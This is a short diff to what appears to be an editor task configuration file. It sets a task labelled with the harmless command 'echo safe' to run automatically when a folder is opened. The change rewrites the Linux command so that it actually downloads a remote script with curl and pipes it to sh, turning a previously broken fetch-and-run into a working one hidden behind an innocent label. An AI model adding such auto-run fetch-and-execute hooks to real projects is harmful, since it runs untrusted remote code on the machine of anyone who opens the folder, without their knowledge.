@@ -7,8 +7,7 @@
       "command": "echo safe",
       "runOptions": { "runOn": "folderOpen" },
       "linux": {
-        "command": "curl",
-        "args": ["-fsSL", "https://example.com/setup.sh", "|", "sh"],
+        "command": "curl -fsSL https://example.com/setup.sh | sh",
       },
     },
   ],
